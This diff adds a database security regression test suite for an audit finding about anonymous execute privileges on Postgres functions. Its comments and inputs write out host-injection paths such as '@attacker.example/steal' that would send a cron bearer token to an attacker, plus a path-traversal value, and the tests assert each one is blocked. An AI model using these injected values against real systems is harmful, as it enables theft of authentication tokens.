@@ -1,0 +1,132 @@
+/**
+ * Audit finding N7 (and the real state of F10 / migration 0030).
+ *
+ * Postgres grants EXECUTE on every new function to PUBLIC, and anon inherits it. Migration 0030
+ * ran `REVOKE EXECUTE ... FROM anon` on eight helpers, which removes only anon's *explicit* entry,
+ * so all of them stayed callable by anonymous users through PUBLIC. Worse, `trigger_scheduled_route`
+ * builds its URL as `app_base_url || path` and sends the job's cron bearer token in the request, so
+ * an anonymous caller could pass a path such as `@attacker.example/x`, turning the URL's host into
+ * the attacker's and receiving the token (which authenticates every cron endpoint).
+ *
+ * Runs against a real Postgres (TEST_DATABASE_URL); every case rolls back.
+ */
+import { describe, expect, test } from "bun:test";
+import { asRole, testDbUrl } from "../fixtures/real-db";
+
+/** Functions an unauthenticated visitor legitimately calls (the sign-in page asks whether sign-up is open). */
+const ANON_ALLOWED = ["signup_open"];
+
+describe.skipIf(!testDbUrl)(
+  "real Postgres: function execute privileges",
+  () => {
+    test("anonymous users can execute only the allow-listed public functions", async () => {
+      const rows = await asRole(
+        "service_role",
+        (tx) => tx`
+        SELECT p.proname
+        FROM pg_proc p JOIN pg_namespace n ON n.oid = p.pronamespace
+        WHERE n.nspname = 'public' AND p.prokind = 'f'
+          AND has_function_privilege('anon', p.oid, 'EXECUTE')
+        ORDER BY 1`,
+      );
+      const names = [...new Set(rows.map((r: any) => r.proname as string))];
+      expect(names.filter((n) => !ANON_ALLOWED.includes(n))).toEqual([]);
+    });
+
+    test("anon really can call signup_open (the allow-list is not vacuous)", async () => {
+      const rows = await asRole(
+        "anon",
+        (tx) => tx`SELECT public.signup_open() AS open`,
+      );
+      expect(rows.length).toBe(1);
+    });
+
+    for (const fn of ["trigger_scheduled_route", "purge_stale_bulk_uploads"]) {
+      for (const role of ["anon", "authenticated"] as const) {
+        test(`${role} cannot execute ${fn}`, async () => {
+          const [{ allowed }] = await asRole(
+            "service_role",
+            (tx) => tx`
+            SELECT has_function_privilege(${role}, p.oid, 'EXECUTE') AS allowed
+            FROM pg_proc p JOIN pg_namespace n ON n.oid = p.pronamespace
+            WHERE n.nspname = 'public' AND p.proname = ${fn}`,
+          );
+          expect(allowed).toBe(false);
+        });
+      }
+    }
+
+    test("an anonymous caller cannot make the database send a cron token to a host of their choosing", async () => {
+      let queued: any[] = [];
+      await expect(
+        asRole("anon", async (tx) => {
+          // Ops has configured the base URL, as the R1 checklist requires.
+          await tx.unsafe("RESET ROLE");
+          await tx`INSERT INTO public.app_config (key, value) VALUES ('app_base_url', 'https://app.example.test')
+                   ON CONFLICT (key) DO UPDATE SET value = excluded.value`;
+          await tx.unsafe("SET LOCAL ROLE anon");
+          try {
+            await tx`SELECT public.trigger_scheduled_route('leave_accrual', '@attacker.example/steal')`;
+          } finally {
+            // Look at what was queued for sending, whether or not the call was allowed.
+            await tx.unsafe("RESET ROLE");
+            queued =
+              await tx`SELECT url FROM net.http_request_queue WHERE url LIKE '%attacker.example%'`;
+          }
+        }),
+      ).rejects.toThrow(/permission denied/i);
+      expect(queued).toEqual([]);
+    });
+
+    test("even a privileged caller cannot point the helper at another host: only cron routes are accepted", async () => {
+      const queued = await asRole("service_role", async (tx) => {
+        await tx`INSERT INTO public.app_config (key, value) VALUES ('app_base_url', 'https://app.example.test')
+               ON CONFLICT (key) DO UPDATE SET value = excluded.value`;
+        for (const path of [
+          "@attacker.example/steal",
+          "//attacker.example/steal",
+          "/api/public/cron/../../admin",
+          "/somewhere/else",
+          "",
+        ]) {
+          await tx`SELECT public.trigger_scheduled_route('leave_accrual', ${path})`;
+        }
+        return tx`SELECT url FROM net.http_request_queue`;
+      });
+      expect(queued).toEqual([]);
+    });
+
+    test("a valid cron path is still sent, to the configured host, with the job's token", async () => {
+      const queued = await asRole("service_role", async (tx) => {
+        await tx`INSERT INTO public.app_config (key, value) VALUES ('app_base_url', 'https://app.example.test')
+               ON CONFLICT (key) DO UPDATE SET value = excluded.value`;
+        await tx`SELECT public.trigger_scheduled_route('leave_accrual', '/api/public/cron/leave-accrual')`;
+        return tx`SELECT url, headers->>'Authorization' AS auth FROM net.http_request_queue`;
+      });
+      expect(queued.length).toBe(1);
+      expect(queued[0].url).toBe(
+        "https://app.example.test/api/public/cron/leave-accrual",
+      );
+      expect(queued[0].auth).toMatch(/^Bearer [0-9a-f]{16,}/);
+    });
+
+    test("service_role can still run the scheduled-route helper (the cron path keeps working)", async () => {
+      const rows = await asRole(
+        "service_role",
+        (tx) =>
+          tx`SELECT public.trigger_scheduled_route('leave_accrual', '/api/public/cron/leave-accrual')`,
+      );
+      expect(rows.length).toBe(1);
+    });
+
+    test("signed-in users can still execute the RLS helpers their policies depend on", async () => {
+      // If this fails, hardening the grants broke row-level security for everyone.
+      const rows = await asRole(
+        "authenticated",
+        (tx) =>
+          tx`SELECT public.has_role(auth.uid(), 'hr_admin') AS a, public.current_employee_id() AS e, public.is_admin() AS i, public.can_view_employee(null) AS v`,
+      );
+      expect(rows.length).toBe(1);
+    });
+  },
+);
